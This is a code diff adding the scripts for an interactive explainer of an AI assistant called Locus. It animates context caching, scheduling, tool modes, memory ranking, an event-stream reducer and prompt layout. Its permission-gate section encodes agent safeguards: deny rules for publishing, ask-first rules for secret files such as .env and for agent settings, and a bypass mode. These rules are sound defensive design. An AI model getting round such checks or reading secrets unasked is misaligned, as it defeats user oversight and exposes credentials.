+  const layout = () => { for (const [k, v] of Object.entries(sizes())) { const s = $(`[data-s="${k}"]`); s.style.width = v / WIN * 100 + "%"; s.style.display = v ? "" : "none"; $("b", s).style.display = v / WIN > (k === "hist" ? .1 : .06) ? "" : "none"; } };
+  const fmt = (n) => Math.round(n).toLocaleString("en");
+  /** Sweeps yellow away from left to right over the parts that must be read, on one clock. */
+  function read(parts, text, then) {
+    const mine = ++token, sz = sizes(), sum0 = parts.reduce((n, p) => n + sz[p], 0), secs = sum0 / TPS;
+    layout();
+    $$(".seg i", tape).forEach((i) => (i.style.transform = `scaleX(${parts.includes(i.parentNode.dataset.s) ? 1 : 0})`));
+    $("#why").textContent = text.replace("{n}", fmt(sum0));
+    const ms = still ? 0 : Math.max(500, secs * 130), t0 = performance.now();
+    const f = (t) => {
+      if (mine !== token) return;
+      const u = ms ? Math.min(1, Math.max(0, (t - t0) / ms)) : 1; let left = u * sum0;
+      for (const p of parts) { const d = Math.min(sz[p], left); left -= d; $(`[data-s="${p}"] i`).style.transform = `scaleX(${sz[p] ? 1 - d / sz[p] : 0})`; }
+      $("#secs").textContent = (secs * u).toFixed(1) + " s";
+      if (u < 1) requestAnimationFrame(f); else if (then) busy = setTimeout(() => mine === token && then(), still ? 0 : 1100);
+    };
+    requestAnimationFrame(f);
+  }
+  const compact = (auto) => { sum = 1500; hist = 0; tail = 500; read(["sum", "tail"], `${auto ? "The reply left more than 70% in use, so the conversation was summarized. " : ""}The summary replaces the older messages. The next message reads {n} tokens once, and the fixed front is still held.`); };
+  const grow = (n) => { hist += tail; tail = n; };
+  const full = () => (2044 + sum + hist + tail) / WIN > .7;
+  const A = {
+    send() { grow(900); read(["tail"], "Only the {n} new tokens are read. Everything before them is still held.", full() ? () => compact(true) : null); },
+    tool() { grow(7500); read(["tail"], "A large result costs {n} tokens once. After that it is held like the rest, but it fills the window.", full() ? () => compact(true) : null); },
+    effort() { hist += tail; tail = 0; read(["fixed", "sum", "hist"], "Qwen4 writes the thinking effort as the very first words, so all {n} tokens are read again. Auto switches effort in a running chat only if this takes under 4 seconds."); },
+    clock() { hist += tail; tail = 0; read(["fixed", "sum", "hist"], "A changing clock near the front spoils everything after it: {n} tokens, for every message. Locus puts the time in your newest message instead."); },
+    compact() { compact(false); },
+  };
+  $("#acts").onclick = (e) => { const a = e.target.dataset.a; if (a) { clearTimeout(busy); if (2044 + sum + hist > WIN * .88) compact(true); else A[a](); } };
+  layout();
+}
+
+/* ---------- scheduler ---------- */
+{
+  const cv = $("#line"), [g, size] = fit(cv), HOLD = 4;
+  let now = 0, typing = -99, cur = null, queue = [{ bg: 1, label: "Naming the chat", at: 1.2 }], past = [], keys = [], shown = "", log = "Idle. Background work may start.", names = ["Updating memory", "Naming the chat", "Compacting"], ni = 0;
+  const say = (t) => (log = t);
+  const stop = (cut) => { past.push({ ...cur, end: now, cut }); const c = cur; cur = null; return c; };
+  function tick(dt) {
+    now += dt;
+    if (cur && now - cur.start >= cur.len) { const c = stop(false); say(c.bg ? `${c.label} is finished.` : "Your answer is finished. Background work may follow."); }
+    if (!cur) {
+      const you = queue.findIndex((q) => !q.bg), hold = HOLD - (now - typing);
+      if (you >= 0) { const q = queue.splice(you, 1)[0]; cur = { ...q, start: now, len: 5 }; say("Your message has the slot."); }
+      else if (queue.length && hold > 0) say(`You were typing. Background work waits ${hold.toFixed(0)} more seconds.`);
+      else { const i = queue.findIndex((q) => q.at <= now); if (i >= 0) { const q = queue.splice(i, 1)[0]; cur = { ...q, start: now, len: 6 }; say(`Nobody is waiting, so “${q.label}” runs.`); } }
+    }
+    past = past.filter((p) => now - p.end < 30); keys = keys.filter((k) => now - k < 30);
+    draw();
+  }
+  function draw() {
+    const { w, h } = size, x0 = w - 70, px = Math.max(24, w / 26), X = (t) => x0 - (now - t) * px;
+    g.clearRect(0, 0, w, h); g.textBaseline = "middle"; g.font = `600 16px ${DISPLAY}`;
+    g.fillStyle = C["petrol-2"]; g.fillRect(0, 50, w, 26); g.fillRect(0, 112, w, 62);
+    g.fillStyle = C.pale; g.fillText("You typing", 0, 34); g.fillText("The slot", 0, 97);
+    g.globalAlpha = .28; g.fillStyle = C.you;
+    keys.forEach((k, i) => { const next = keys[i + 1] ?? Infinity, e = Math.min(k + HOLD, next, now); g.fillRect(X(k), 50, (e - k) * px, 26); });
+    g.globalAlpha = 1; keys.forEach((k) => g.fillRect(X(k) - 2, 50, 5, 26));
+    for (const p of cur ? [...past, { ...cur, end: now }] : past) {
+      const a = X(p.start), b = X(p.end); if (b < 0) continue;
+      g.fillStyle = p.bg ? C.back : C.now; g.fillRect(a, 112, b - a, 62);
+      g.save(); g.beginPath(); g.rect(a, 112, b - a, 62); g.clip(); g.fillStyle = C.ink; g.fillText(p.label, Math.max(a, 0) + 10, 143); g.restore();
+      if (p.cut) { g.fillStyle = "#fff"; g.fillRect(b - 4, 104, 4, 78); g.textAlign = "right"; g.fillText("stopped", b, 194); g.textAlign = "left"; }
+    }
+    g.fillStyle = "#fff"; g.fillRect(x0, 40, 3, 144); g.fillText("now", x0 + 10, 97);
+    const q = queue.map((j) => `<span class="job${j.bg ? "" : " you"}">${j.label}</span>`).join("") || "Nothing";
+    if (q !== shown) $("#queue").innerHTML = shown = q;
+    if ($("#slog").textContent !== log) $("#slog").textContent = log;
+  }
+  $("#sType").onclick = () => { typing = now; keys.push(now); if (cur) say(cur.bg ? "Typing does not stop running work, but nothing new will start." : log); };
+  $("#sSend").onclick = () => {
+    if (queue.some((q) => !q.bg) || (cur && !cur.bg)) return say("An answer is already on its way.");
+    queue.push({ label: "Your message" });
+    if (cur?.bg) { const c = stop(true); queue.push({ bg: 1, label: c.label, at: now + .5 }); }
+  };
+  $("#sJob").onclick = () => { const label = names[ni++ % names.length]; if (cur?.label === label || queue.some((q) => q.label === label)) return say(`“${label}” is already waiting or running.`); queue.push({ bg: 1, label, at: now }); if (cur && !cur.bg) say("Background work waits until your answer is finished."); };
+  animate(cv, tick);
+}
+
+/* ---------- modes ---------- */
+{
+  const chat = ["run_js", "python", "render_ui", "render_app", "artifact_create", "artifact_edit", "memory_save"];
+  const both = ["web_search", "web_fetch", "memory_search", "ask_user", "read_blob", "Skill", "ToolSearch", "UseTool"];
+  const code = ["Read", "Edit", "Write", "Glob", "Grep", "Bash", "BashOutput", "Preview", "TodoWrite", "ExitPlanMode"];
+  $("#venn").innerHTML = [["chat", "Chat only", chat], ["both", "In both", both], ["code", "Code only", code]].map(([k, t, l]) => `<div data-g="${k}"><h3>${t}</h3><ul>${l.map((x) => `<li>${x}</li>`).join("")}</ul></div>`).join("");
+  const rows = [
+    ["Tools in the prompt", "15", "18"], ["Fixed prompt", "2,044 tokens", "2,511 tokens"], ["Steps in one run", "Up to 10", "Up to 120"], ["Longest answer", "16,384 tokens", "32,768 tokens"],
+    ["Automatic thinking effort", "Guessed from your message: off, low or high", "Always high"], ["When the model stops", "The turn ends", "Type errors, unseen page changes and your project check are looked at first"], ["Runs at the same time", "One per chat", "One per project folder"],
+  ];
+  $("#facts tbody").innerHTML = rows.map(([a, b, c]) => `<tr><th>${a}</th><td data-g="chat">${b}</td><td data-g="code">${c}</td></tr>`).join("");
+  const set = (m) => { $$("#modeSw button").forEach((b) => b.setAttribute("aria-checked", b.dataset.m === m)); $$("#venn > div, #facts td").forEach((d) => d.classList.toggle("on", d.dataset.g === m || d.dataset.g === "both")); };
+  $("#modeSw").onclick = (e) => e.target.dataset.m && set(e.target.dataset.m);
+  set("chat");
+}
+
+/* ---------- permission gate: the order of decide() in code/permissions.ts ---------- */
+const GATE = {
+  // e: edit, r: read-only, g: protected file, s: may hold secrets, k: why auto mode asks
+  reqs: [
+    { t: "Read src/app.ts", r: 1 }, { t: "Read .env", r: 1, s: 1 }, { t: "Edit src/app.ts", e: 1 }, { t: "Edit .claude/settings.json", e: 1, g: 1 },
+    { t: "git status", r: 1 }, { t: "npm test", allow: 1 }, { t: "npm run build" }, { t: "git push", k: "it publishes commits" }, { t: "npm run deploy", ask: 1 }, { t: "npm publish", deny: 1, k: "it publishes or signs in" },
+  ],
+  modes: { plan: "Plan", default: "Ask for edits", acceptEdits: "Accept edits", auto: "Auto", bypass: "Bypass" },
+  gates: [
+    ["Deny rules", "Hold in every mode", (q) => q.deny && ["deny", "A deny rule of the project blocks it."]],
+    ["Plan mode", "Nothing may change yet", (q, m) => m === "plan" && !q.r && ["deny", "Plan mode only allows reading."]],
+    ["Bypass mode", "Skips all that follows", (q, m) => m === "bypass" && ["allow", "Bypass skips the remaining questions."]],
+    ["Ask rules", "The project wants a question", (q) => q.ask && ["ask", "An ask rule of the project applies."]],
+    ["Protected files", "Settings, automation, secrets", (q) => q.g && ["ask", "This file controls the agent, so changing it asks even in auto mode."]],
+    ["Allow rules", "Includes your “always allow”", (q) => q.allow && ["allow", "An allow rule covers this command."]],
+    ["Secret files", "Such as .env and keys", (q) => q.s && ["ask", "This file may hold secrets."]],
+    ["Read-only", "Known commands and options", (q) => q.r && ["allow", "It only reads inside the project."]],
+    ["The mode decides", "Edits, then commands", (q, m) => q.e ? (m === "default" ? ["ask", "Edits need your yes in this mode."] : ["allow", "Edits run freely here, because a turn can be undone."]) : m === "auto" ? (q.k ? ["ask", `Auto mode still asks, because ${q.k}.`] : ["allow", "Nothing risky was found and it stays in the project."]) : ["ask", "Commands that can change things need your yes."]],
+  ],
+  decide(q, m) { for (let i = 0; i < this.gates.length; i++) { const v = this.gates[i][2](q, m); if (v) return { i, what: v[0], why: v[1] }; } },
+};
+{
+  let q = 2, m = "acceptEdits", job = 0;
+  const WORD = { allow: "It runs", ask: "You are asked", deny: "It is blocked" }, ball = Object.assign(document.createElement("div"), { id: "ball" });
+  $("#reqs").innerHTML = GATE.reqs.map((r, i) => `<button role="radio" data-q="${i}">${r.t}</button>`).join("");
+  $("#pmodes").innerHTML = Object.entries(GATE.modes).map(([k, t]) => `<button class="btn" role="radio" data-m="${k}">${t}</button>`).join("");
+  $("#gates").innerHTML = GATE.gates.map(([a, b]) => `<li><b>${a}</b><span>${b}</span></li>`).join("");
+  $("#gates").append(ball);
+  const li = $$("#gates li");
+  async function drop() {
+    const mine = ++job, d = GATE.decide(GATE.reqs[q], m), v = $("#verdict");
+    $$("#reqs button").forEach((b) => b.setAttribute("aria-checked", +b.dataset.q === q)); $$("#pmodes button").forEach((b) => b.setAttribute("aria-checked", b.dataset.m === m));
+    li.forEach((x) => (x.className = "")); v.className = ""; v.innerHTML = ""; ball.style.background = "#fff";
+    for (let i = 0; i <= d.i; i++) {
+      ball.style.transition = still || !i ? "background .2s" : "top .2s cubic-bezier(.5,0,.8,.6), background .2s";
+      ball.style.top = li[i].offsetTop + li[i].offsetHeight / 2 - 12 + "px";
+      if (!still) await new Promise((r) => setTimeout(r, 230));
+      if (mine !== job) return;
+      li[i].className = i === d.i ? "hit" : "passed";
+    }
+    ball.style.background = { allow: C.kept, ask: C.you, deny: "#fff" }[d.what];
+    v.className = d.what; v.innerHTML = `<b>${WORD[d.what]}</b>${d.why}`;
+  }
+  $("#reqs").onclick = (e) => { if (e.target.dataset.q) { q = +e.target.dataset.q; drop(); } };
+  $("#pmodes").onclick = (e) => { if (e.target.dataset.m) { m = e.target.dataset.m; drop(); } };
+  addEventListener("resize", () => drop());
+  drop();
+}
+
+/* ---------- memory fusion: the weights and formula of memory/store.ts ---------- */
+{
+  const facts = { a: "Atlas API deploys with Docker", b: "Prefers small deploys", c: "Atlas is due in March", d: "API keys live in the vault" };
+  const lists = [["Matching words", 1, ["a", "b", "d", "c"]], ["Matching names", .9, ["a", "c"]], ["Importance", .25, ["c", "a", "d", "b"]], ["Newest", .15, ["b", "c", "a", "d"]]];
+  const score = (id) => lists.reduce((n, [, w, l]) => n + (l.includes(id) ? w / (60 + l.indexOf(id) + 1) : 0), 0);
+  const order = Object.keys(facts).sort((x, y) => score(y) - score(x)), max = score(order[0]);
+  const hue = { a: C.now, b: C.back, c: C.kept, d: C.you }, X = (i) => 90 + i * 185, Y = (r) => 82 + r * 66;
+  let s = "";
+  lists.forEach(([t, w], i) => (s += `<text x="${X(i)}" y="22" text-anchor="middle" fill="#fff" font-size="18" font-weight="600">${t}</text><text x="${X(i)}" y="44" text-anchor="middle" fill="${C.pale}" font-size="15">weight ${w}</text>`));
+  s += `<text x="${X(4) - 14}" y="22" fill="#fff" font-size="18" font-weight="600">Result</text>`;
+  for (const id of Object.keys(facts)) {
+    const pts = lists.flatMap(([, , l], i) => (l.includes(id) ? [[X(i), Y(l.indexOf(id))]] : [])); pts.push([X(4), Y(order.indexOf(id))]);
+    const d = pts.map(([x, y], i) => { if (!i) return `M${x} ${y}`; const [px, py] = pts[i - 1], m = (x - px) / 2; return `C${px + m} ${py} ${x - m} ${y} ${x} ${y}`; }).join("");
+    s += `<path class="fl" pathLength="1" d="${d}" fill="none" stroke="${hue[id]}" stroke-width="7" stroke-linecap="round"/>`;
+    pts.slice(0, -1).forEach(([x, y]) => (s += `<circle cx="${x}" cy="${y}" r="13" fill="${hue[id]}"/><circle cx="${x}" cy="${y}" r="5" fill="${C.petrol}"/>`));
+    const y = Y(order.indexOf(id));
+    s += `<rect x="${X(4)}" y="${y - 14}" width="${230 * score(id) / max}" height="28" fill="${hue[id]}"/><text x="${X(4)}" y="${y + 32}" fill="#fff" font-size="16">${facts[id]}</text>`;
+  }
+  const f = $("#fuse"); f.innerHTML = s;
+  if (!still) {
+    const ls = $$(".fl", f); ls.forEach((p) => { p.style.strokeDasharray = 1; p.style.strokeDashoffset = 1; });
+    const o = new IntersectionObserver(([e]) => { if (!e.isIntersecting) return; o.disconnect(); ls.forEach((p) => p.animate([{ strokeDashoffset: 1 }, { strokeDashoffset: 0 }], { duration: 1600, easing: "ease-in-out", fill: "forwards" })); }, { threshold: .4 });
+    o.observe(f);
+  }
+}
+
+/* ---------- source links ---------- */
+$$(".srcs").forEach((p) => (p.innerHTML = p.dataset.src.split(" ").map((f) => `<a href="../src/${f}">${f.replace(/^server\//, "")}</a>`).join(" ")));
+const esc = (s) => String(s).replace(/[&<>]/g, (c) => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;" })[c]);
+const pause = (ms) => new Promise((r) => setTimeout(r, still ? 0 : ms));
+
+/* ---------- src/shared/reducer.ts, bundled unchanged ---------- */
+"use strict";var LocusReducer=(()=>{var p=Object.defineProperty;var T=Object.getOwnPropertyDescriptor;var b=Object.getOwnPropertyNames;var h=Object.prototype.hasOwnProperty;var A=(t,e)=>{for(var r in e)p(t,r,{get:e[r],enumerable:!0})},y=(t,e,r,n)=>{if(e&&typeof e=="object"||typeof e=="function")for(let s of b(e))!h.call(t,s)&&s!==r&&p(t,s,{get:()=>e[s],enumerable:!(n=T(e,s))||n.enumerable});return t};var S=t=>y(p({},"__esModule",{value:!0}),t);var I={};A(I,{applyEvent:()=>O,emptyDraft:()=>N});function k(t){let e=t.trim();if(!e)return;try{return JSON.parse(e)}catch{}let r=_(e);if(r!==null)try{return JSON.parse(r)}catch{return}}function _(t){let e=[],r="",n=0,s=!1,u=!1,f="",g=[],c=()=>{f=r,g=e.map(a=>({...a}))};for(;n<t.length&&t[n]!=="{"&&t[n]!=="[";)n++;if(n>=t.length)return null;for(;n<t.length;n++){let a=t[n];if(s){if(r+=a,u)u=!1;else if(a==="\\")u=!0;else if(a==='"'){s=!1;let l=e[e.length-1];l&&!(l.kind==="obj"&&l.expectKey)&&c()}continue}if(a==='"'){s=!0,r+=a;continue}if(a==="{"||a==="["){e.push({kind:a==="{"?"obj":"arr",expectKey:a==="{"}),r+=a,c();continue}if(a==="}"||a==="]"){if(e.pop(),r+=a,c(),e.length===0)return r;continue}if(a===":"){let l=e[e.length-1];l&&(l.expectKey=!1),r+=a;continue}if(a===","){let l=e[e.length-1];l?.kind==="obj"&&(l.expectKey=!0),r+=a;continue}if(r+=a,/[\d.eE+\-a-z]/.test(a)){let l=t[n+1];if(l===void 0)continue;/[\s,}\]]/.test(l)&&c()}}if(s){let a=e[e.length-1];if(a&&!(a.kind==="obj"&&a.expectKey)){let o=r;return u&&(o=o.slice(0,-1)),o=o.replace(/\\u[0-9a-fA-F]{0,3}$/,""),d(o+'"',e)}}return d(m(f),g)}function m(t){return t.replace(/[,:\s]+$/,"")}function d(t,e){let r=t.replace(/,\s*$/,"");for(let n=e.length-1;n>=0;n--)r+=e[n].kind==="obj"?"}":"]";return r}var R=8e3;function N(){return{parts:[],status:"running",progress:null,usage:null,context:null,interrupt:null,error:null,step:0}}function O(t,e,r=Date.now()){switch(e.type){case"RUN_STARTED":t.status="running";break;case"STEP_STARTED":t.step=e.step;break;case"REASONING_MESSAGE_START":t.parts.push({type:"reasoning",text:"",startedAt:r}),t.progress={phase:"decode"};break;case"REASONING_MESSAGE_CONTENT":{let n=t.parts[t.parts.length-1];n?.type==="reasoning"&&n.endedAt===void 0?n.text+=e.delta:t.parts.push({type:"reasoning",text:e.delta,startedAt:r});break}case"REASONING_MESSAGE_END":{let n=C(t.parts,"reasoning");n&&n.endedAt===void 0&&(n.endedAt=r);break}case"TEXT_MESSAGE_START":t.parts.push({type:"text",text:""}),t.progress={phase:"decode"};break;case"TEXT_MESSAGE_CONTENT":{let n=t.parts[t.parts.length-1];n?.type==="text"?n.text+=e.delta:t.parts.push({type:"text",text:e.delta});break}case"TEXT_MESSAGE_END":break;case"TOOL_CALL_START":t.parts.push({type:"tool",id:e.toolCallId,name:e.toolCallName,argsText:"",status:"streaming",startedAt:r}),t.progress={phase:"decode"};break;case"TOOL_CALL_ARGS":{let n=i(t,e.toolCallId);if(n){n.argsText+=e.delta;let s=k(n.argsText);s!==void 0&&(n.args=s)}break}case"TOOL_CALL_END":{let n=i(t,e.toolCallId);n&&(e.args!==void 0&&(n.args=e.args),n.status="running");break}case"TOOL_CALL_RESULT":{let n=i(t,e.toolCallId);n&&(n.status=e.status,n.result=e.result,delete n.live,delete n.ask,n.endedAt=r),t.interrupt?.toolCallId===e.toolCallId&&x(t);break}case"CUSTOM":switch(e.name){case"progress":t.progress=e.value;break;case"usage":t.usage=e.value;break;case"context":t.context=e.value.tokens;break;case"interrupt":{t.interrupt=e.value,t.status="waiting";let n=i(t,e.value.toolCallId);n&&(n.status="waiting",n.ask=e.value);break}case"notice":t.parts.push({type:"notice",tone:e.value.tone,text:e.value.text});break;case"output":{let n=i(t,e.value.toolCallId);n&&(n.live=((n.live??"")+e.value.delta).slice(-R));break}case"answered":{let n=i(t,e.value.toolCallId);n&&n.status==="waiting"&&(n.status="running",delete n.ask),x(t);break}case"steer":t.parts.push({type:"steer",text:e.value.text});break;case"permission":case"changes":case"artifact":break}break;case"RUN_FINISHED":t.usage=e.usage,t.status="done",t.progress=null,E(t,r);break;case"RUN_ERROR":t.status=e.code==="cancelled"?"cancelled":"error",t.error=e.code==="cancelled"?null:e.message,t.progress=null,E(t,r);break}return t}function x(t){let e=t.parts.find(r=>r.type==="tool"&&r.status==="waiting");t.interrupt=e?.ask??null,t.status=e?"waiting":"running"}function E(t,e){for(let r of t.parts)r.type==="reasoning"&&r.endedAt===void 0&&(r.endedAt=e),r.type==="tool"&&(r.status==="streaming"||r.status==="running"||r.status==="waiting")&&(r.status="error",r.result={...r.result??{},error:r.result?.error??"Interrupted before the tool finished."},r.endedAt=e,r.live&&!r.result.detail&&(r.result.detail=r.live),delete r.live,delete r.ask)}function i(t,e){for(let r=t.parts.length-1;r>=0;r--){let n=t.parts[r];if(n.type==="tool"&&n.id===e)return n}}function C(t,e){for(let r=t.length-1;r>=0;r--)if(t[r].type===e)return t[r]}return S(I);})();
+
+/* ---------- event stream ---------- */
+const LINES = [
+  'emit(RUN_STARTED)', 'for (step = 1; step <= maxSteps; step++) {', '  base = await fitContext(base, appended)', '  lease = await scheduler.acquire("interactive")',
+  '  r = await streamStep([...base, ...appended])', '  lease.release()', '  appended.push(r.assistant)', '  if (!r.calls.length) {', '    if (steer()) continue', '    feedback = await session?.beforeStop()',
+  '    if (!feedback) break', '    appended.push(feedback); continue', '  }', '  await executeTools(r.calls)  // slot is free here', '  steer()  // what you typed meanwhile', '  save("interrupted")  // survives a crash', '}', 'changes = await session?.publishChanges()', 'emit(RUN_FINISHED); save(finish)', 'fileExchange(); reflector.afterTurn()',
+];
+const EVENTS = (() => {
+  const out = [], ev = (line, type, rest = {}) => out.push([line, { type, ...rest }]), cu = (line, name, value) => ev(line, "CUSTOM", { name, value });
+  const say = (kind, ...deltas) => { ev(4, kind + "_MESSAGE_START"); deltas.forEach((delta) => ev(4, kind + "_MESSAGE_CONTENT", { delta })); ev(4, kind + "_MESSAGE_END"); };
+  const call = (id, name, ...parts) => { ev(4, "TOOL_CALL_START", { toolCallId: id, toolCallName: name }); parts.forEach((delta) => ev(4, "TOOL_CALL_ARGS", { toolCallId: id, delta })); };
+  const end = (id, args) => ev(4, "TOOL_CALL_END", { toolCallId: id, args }), done = (id, result) => ev(13, "TOOL_CALL_RESULT", { toolCallId: id, status: "done", result });
+  const use = (promptTokens, cachedTokens, completionTokens, tokens, reasoningTokens) => { cu(6, "context", { tokens }); cu(6, "usage", { promptTokens, cachedTokens, completionTokens, reasoningTokens, ms: 4000 }); };
+  ev(0, "RUN_STARTED", { runId: "run_1", conversationId: "c_1", messageId: "m_2", parentId: "m_1", effort: "high" });
+  ev(1, "STEP_STARTED", { step: 1 });
+  cu(4, "progress", { phase: "prefill", processed: 2600, total: 2600, cache: 2511 });
+  say("REASONING", "The total is wrong. ", "I should read the function and its test.");
+  call("a", "Read", '{"file_path":', '"src/cart.ts"}'); call("b", "Grep", '{"pattern":"total\\\\("}');
+  end("a", { file_path: "src/cart.ts" }); end("b", { pattern: "total\\(" });
+  use(2600, 2511, 96, 2696, 17); done("b", { summary: "3 matches" }); done("a", { summary: "src/cart.ts, 48 lines" }); ev(15, "STEP_FINISHED", { step: 1 });
+  ev(1, "STEP_STARTED", { step: 2 });
+  say("REASONING", "The sum starts at 1 instead of 0.");
+  call("c", "Edit", '{"file_path":"src/cart.ts",', '"old_string":"let sum = 1",', '"new_string":"let sum = 0"}');
+  const edit = { file_path: "src/cart.ts", old_string: "let sum = 1", new_string: "let sum = 0" }; end("c", edit);
+  use(5900, 5207, 171, 3375, 27);
+  cu(13, "interrupt", { kind: "approval", toolCallId: "c", question: "Change src/cart.ts?", options: [], allowText: true, approval: { tool: "Edit", reason: "edits need your OK in this mode", path: "src/cart.ts" } });
+  cu(13, "answered", { toolCallId: "c" });
+  done("c", { summary: "Edited src/cart.ts", path: "src/cart.ts", added: 1, removed: 1 });
+  cu(14, "steer", { text: "Also tell me why the test missed it." }); ev(15, "STEP_FINISHED", { step: 2 });
+  ev(1, "STEP_STARTED", { step: 3 });
+  say("TEXT", "Fixed: `sum` started at 1. ", "The test only checked that the total ", "was greater than zero.");
+  use(9390, 8582, 214, 3533, 27);
+  cu(17, "changes", { files: 1, added: 1, removed: 1 });
+  ev(18, "RUN_FINISHED", { messageId: "m_2", usage: { promptTokens: 9390, cachedTokens: 8582, completionTokens: 214, reasoningTokens: 27, ms: 12000 } });
+  return out;
+})();
+{
+  const { applyEvent, emptyDraft } = LocusReducer;
+  let sent = 0, seen = 0, draft = emptyDraft(), open = true, playing = false, job = 0;
+  $("#code").innerHTML = LINES.map((l) => `<div>${esc(l)}</div>`).join("");
+  const wire = $("#wire"), dr = $("#draft");
+  const brief = (e) => { const { type, name, ...r } = e, v = name ? r.value : r; const s = JSON.stringify(v); return s === "{}" ? "" : s.length > 110 ? s.slice(0, 108) + " …" : s; };
+  const part = (p) => p.type === "tool"
+    ? `<div class="tool ${p.status}">${p.name}, ${p.status}<br>${esc(p.status === "waiting" ? p.ask.question + " " + p.ask.approval.reason : p.result?.summary ?? p.argsText)}</div>`
+    : `<div class="p ${p.type}">${p.type === "steer" ? "You: " : ""}${esc(p.text)}</div>`;
+  function paint() {
+    const line = sent ? EVENTS[sent - 1][0] : -1, e = sent ? EVENTS[sent - 1][1] : null;
+    $$("#code div").forEach((d, i) => d.classList.toggle("on", i === line));
+    dr.classList.toggle("off", !open);
+    dr.innerHTML = draft.parts.map(part).join("") || (sent ? "" : '<div class="p reasoning">Nothing yet.</div>'); dr.scrollTop = 1e6;
+    $$("#wire div").forEach((d, i) => { d.classList.toggle("new", i === sent - 1); d.classList.toggle("unseen", i >= seen); });
+    const held = line === 4, ask = e?.name === "interrupt", over = e?.type === "RUN_FINISHED";
+    $("#eState").innerHTML = `<span class="${held ? "slot" : ""}"><i></i>Slot ${held ? "held by this run" : "free"}</span><span class="${ask ? "wait" : ""}"><i></i>${ask ? "Waiting for your answer" : over ? "Run finished" : sent ? "Working" : "Not started"}</span><span class="${open ? "live" : ""}"><i></i>${open ? `Tab open, seen event ${seen}` : `Tab closed, last seen event ${seen}`}</span>`;
+    $("#eRun").textContent = playing ? "Pause" : sent === EVENTS.length ? "Run again" : sent ? "Go on" : "Run";
+    $("#eStep").disabled = sent === EVENTS.length; $("#eTab").textContent = open ? "Close the tab" : "Reopen the tab";
+  }
+  const receive = () => { while (open && seen < sent) applyEvent(draft, structuredClone(EVENTS[seen++][1])); };
+  function emit() {
+    const [, e] = EVENTS[sent++];
+    wire.insertAdjacentHTML("beforeend", `<div><span>${sent}</span><span>${e.type === "CUSTOM" ? "CUSTOM " + e.name : e.type}<small>${esc(brief(e))}</small></span></div>`);
+    receive(); paint(); wire.scrollTop = 1e6;
+  }
+  const reset = () => { sent = seen = 0; draft = emptyDraft(); open = true; wire.innerHTML = ""; };
+  async function play() {
+    const mine = ++job;
+    while (playing && mine === job && sent < EVENTS.length) { emit(); const n = EVENTS[sent - 1][1].name; await new Promise((r) => setTimeout(r, n === "interrupt" ? 2200 : n === "answered" ? 900 : 420)); }
+    if (mine === job) { playing = false; paint(); }
+  }
+  $("#eRun").onclick = () => { if (playing) { playing = false; job++; return paint(); } if (sent === EVENTS.length) reset(); playing = true; play(); };
+  $("#eStep").onclick = () => { playing = false; job++; emit(); };
+  $("#eTab").onclick = async () => {
+    if (open) { open = false; return paint(); }
+    // The server replays what came after the last seen number, then goes on live.
+    const until = sent; open = true;
+    while (seen < until) { applyEvent(draft, structuredClone(EVENTS[seen++][1])); paint(); await pause(45); }
+    receive(); paint();
+  };
+  paint();
+}
+
+/* ---------- prompt anatomy ---------- */
+{
+  const B = {
+    effort: ["Thinking effort", "template", "Reasoning effort is set to low.", "Written by the chat template from chat_template_kwargs.reasoning_effort, before everything else. A new value moves every later token."],
+    tools: ["15 tool definitions", "tools", '[\n  { "type": "function", "function": {\n      "name": "web_search",\n      "description": "…",\n      "parameters": { … } } },\n  … 14 more, always in the order of CHAT_TOOLS\n]', "Connected apps and skills are not here. ToolSearch finds them and UseTool runs them, so connecting an app changes no prompt."],
+    system: ["Instructions and profile", "system", "You are Locus, the user's personal assistant, running on their own computer. …\n\n<user_profile>\n- The user prefers small deploys.\n</user_profile>", "conversations.system_snapshot, frozen at the first turn. No dates or counters. strata_prefix pins a checkpoint at its end, so a new chat starts from here."],
+    u1: ["Your first message", "user", "<context>\ntime: Mon, 28 Dec 2026, 14:05\n<memory>\n- Atlas API deploys with Docker (2026-12-20)\n</memory>\n</context>\n\nHow do I deploy the Atlas API?", "messages.llm, stored exactly as sent. What changes from turn to turn, such as time and recalled facts, lives here."],
+    a1: ["Tool call and thinking", "assistant", '{ "role": "assistant",\n  "content": "",\n  "reasoning_content": "The deploy guide may have changed. …",\n  "tool_calls": [{ "id": "call_0", "type": "function",\n    "function": { "name": "web_search", "arguments": "{\\"query\\": …}" } }] }', "The thinking is sent back in later steps. In the runs cited in ARCHITECTURE.md §10 that alone took a bare loop from 40% to 67% of tasks solved."],
+    t1: ["Tool result", "tool", '{ "role": "tool",\n  "tool_call_id": "call_0",\n  "content": "1. Deploying with Docker …" }', "Every call needs a result. If a run is stopped, closeDangling() adds one saying it was cancelled. Old results may later be replaced by a short note."],
+    a2: ["The answer", "assistant", "Build the image, push it, then …", "The slot already holds these tokens, because it wrote them."],
+    u2: ["Your second message", "user", "<context>\ntime: Mon, 28 Dec 2026, 14:09\n</context>\n\nAnd how do I roll back?", "The only part that has to be read. A fact already in the snapshot is not recalled again."],
+    sum: ["Summary of earlier messages", "system", "<earlier_conversation_summary>\nGoal: deploy the Atlas API with Docker. …\n</earlier_conversation_summary>", "messages.summary of the message where compaction happened. assemble() starts after the newest one on the path."],
+  };
+  const T = [
+    ["First message", ["effort", "tools", "system", "u1"], ["u1"], []], ["While answering", ["effort", "tools", "system", "u1", "a1", "t1", "a2"], ["t1"], ["a1", "a2"]],
+    ["Second message", ["effort", "tools", "system", "u1", "a1", "t1", "a2", "u2"], ["u2"], []], ["After compaction", ["effort", "tools", "system", "sum", "u2"], ["sum", "u2"], []],
+  ];
+  let cur = 0, pick = "u1";
+  $("#turns").innerHTML = T.map(([t], i) => `<button class="btn" role="radio" data-i="${i}">${t}</button>`).join("");
+  const word = (id) => (T[cur][2].includes(id) ? "read now" : T[cur][3].includes(id) ? "written now" : "held");
+  const inside = () => { const [t, role, body, note] = B[pick]; $("#inside").innerHTML = `<p class="cap">${t}, <code>${role}</code></p><pre>${esc(body)}</pre><p style="margin-top:18px">${esc(note)}</p>`; $$("#blocks button").forEach((b) => b.setAttribute("aria-pressed", b.dataset.b === pick)); };
+  function show(i) {
+    const before = new Set($$("#blocks button").map((b) => b.dataset.b)); cur = i;
+    $$("#turns button").forEach((b, n) => b.setAttribute("aria-checked", n === i));
+    $("#blocks").innerHTML = T[i][1].map((id) => `<button data-b="${id}" class="${T[i][2].includes(id) ? "fresh" : T[i][3].includes(id) ? "made" : ""}">${B[id][0]}<small>${word(id)}</small></button>`).join("");
